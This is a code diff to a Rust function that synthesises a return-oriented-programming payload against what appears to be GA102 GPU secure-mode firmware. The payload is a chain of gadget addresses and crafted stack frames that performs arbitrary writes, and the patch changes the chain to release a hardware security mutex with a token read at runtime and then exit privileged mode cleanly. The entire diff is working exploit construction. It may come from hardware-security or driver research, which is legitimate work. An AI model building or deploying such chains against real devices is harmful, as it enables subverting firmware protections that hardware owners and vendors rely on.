@@ -342,6 +342,13 @@ pub fn synth_ga102_writes(writes: &[(u32, u32)]) -> Vec<u8> {
 /// question is closed (the grid walks green at both the EC48/EC74
 /// landing and the B2/B4 boots; the canary zeros there = the post-walk
 /// erase race, not non-delivery).
+///
+/// The last writer does NOT route to the 0xD52 teardown (which entered
+/// with r10=0, i.e. mutex 0 = 0x8e0c, mismatched, and returned into
+/// GA_FILL). It instead runs the dynamic SE mutex 3 release + 0x81EE
+/// clean HS exit in place: 0x0860 reads the live token T from 0x8e18
+/// into the 0x0dea frame's r2 slot, 0x0dae's release body writes
+/// 0x8e18<-0 and 0x8e08<-T, then 0x81EE exits cleanly.
 pub fn synth_ga102_pivot(writes: &[(u32, u32)]) -> Vec<u8> {
     assert!(
         (2..=GA102_PIVOT_MAX_WRITES).contains(&writes.len()),
@@ -374,17 +381,56 @@ pub fn synth_ga102_pivot(writes: &[(u32, u32)]) -> Vec<u8> {
     put(0xE670, 0x1101); // form pc = writer-2
     put(0xE674, 0x860); // writer-2 route = popper (mid-chain)
     // mid-chain units: writer-k's tail route = the popper (delivering V/A
-    // for write-{k+1}) until the last writer, whose route = the teardown.
+    // for write-{k+1}) until the last writer, whose route = the dynamic
+    // SE mutex 3 release + 0x81EE clean HS exit (see below).
     // Each unit: route word, popper frame (r6..r1 zeros, r0 = V, pad,
     // pc = token), token frame (r3..r1 zeros, r0 = A, pad, pc = form),
     // form frame (r2/r1/r0/pad zeros, pc = the next writer), pitch 0x54.
     for k in 2..=writes.len() {
         let rk = 0xE674u64 + 0x54 * (k as u64 - 2);
         let is_last_writer = k == writes.len();
-        put(rk as u32, if is_last_writer { 0xD52 } else { 0x860 });
         if is_last_writer {
+            // Dynamic SE mutex 3 release + 0x81EE clean HS exit.
+            // The old 0xD52 teardown entered with r10=0 (mutex 0 = 0x8e0c),
+            // mismatched, and returned into GA_FILL (0x19c self-loop).
+            // For k <= 58 (rk <= 0xF8D4), the 0x78-byte release block fits
+            // inline below the 0xF974 entry window. For k == 59 (rk = 0xF928),
+            // rk + 0x54 = 0xF97C would collide with write-1's 0x1101 pc, so
+            // hop twice via 0x699E (mpopaddret $r0 -0x1344) into empty free
+            // DMEM at 0xD8B0 (payload 0xD2B0):
+            //   0xFF28 -> 0x699E (sp=0xFF2C -> pop r0 -> 0xFF30-0x1344 = 0xEBEC)
+            //   0xEBEC -> 0x699E (sp=0xEBF0 -> pop r0 -> 0xEBF4-0x1344 = 0xD8B0)
+            let r = if rk + 0x78 < 0xF974 {
+                rk as u32
+            } else {
+                put(rk as u32, 0x699E);
+                put(0xE5EC, 0x699E);
+                0xD2B0
+            };
+            let dmem_r2_slot = r + 0x634; // DMEM address of 0x0dea frame r2 slot (payload r+0x34)
+            put(r, 0x0860);              // writer-N tail -> mpopaddret r6 0x4 (sp enters at r+0x604)
+            put(r + 0x04, 0);            // 0x0860 r6 = 0
+            put(r + 0x08, 0xFF);         // 0x0860 r5 = 0xFF (forces cmp b8 r5 r9 mismatch at 0x0da9)
+            put(r + 0x0C, 0);            // 0x0860 r4 = 0
+            put(r + 0x10, 0x8E18);       // 0x0860 r3 = SE mutex 3 address
+            put(r + 0x14, dmem_r2_slot); // 0x0860 r2 = DMEM ptr for 0xd03 -> writes live token T into r+0x34
+            put(r + 0x18, 0);            // 0x0860 r1 = 0
+            put(r + 0x1C, 0);            // 0x0860 r0 = 0
+            // r+0x20 stays GA_FILL (pad)
+            put(r + 0x24, 0x0D92);       // 0x0860 pc -> reads 0x8e18 into D[r+0x634], mismatches -> 0x0dea (sp=r+0x628)
+            put(r + 0x28, 0);            // 0x0dea r5 = 0
+            put(r + 0x2C, 0);            // 0x0dea r4 = 0
+            put(r + 0x30, 0x8E18);       // 0x0dea r3 = 0x8E18
+            // r+0x34 written at runtime by 0xd03 with live token T -> popped into r2
+            put(r + 0x38, 0);            // 0x0dea r1 = 0
+            put(r + 0x3C, 0);            // 0x0dea r0 = 0
+            // r+0x40..0x44 stay GA_FILL (canary at r+0x644)
+            put(r + 0x48, 0x84C8);       // 0x0dea pc -> mov r10 r0 (=0), sp enters at r+0x64C, canary at r+0x650
+            put(r + 0x54, 0x0DAE);       // 0x84C8 pc -> 0x0dae release body (0x8e18<-0, 0x8e08<-T), sp enters at r+0x658, canary at r+0x674
+            put(r + 0x78, 0x81EE);       // 0x0dea pc -> HS clean exit
             continue;
         }
+        put(rk as u32, 0x860);
         put((rk + 4) as u32, 0); // popper r6
         put((rk + 8) as u32, 0); // popper r5
         put((rk + 0xC) as u32, 0); // popper r4
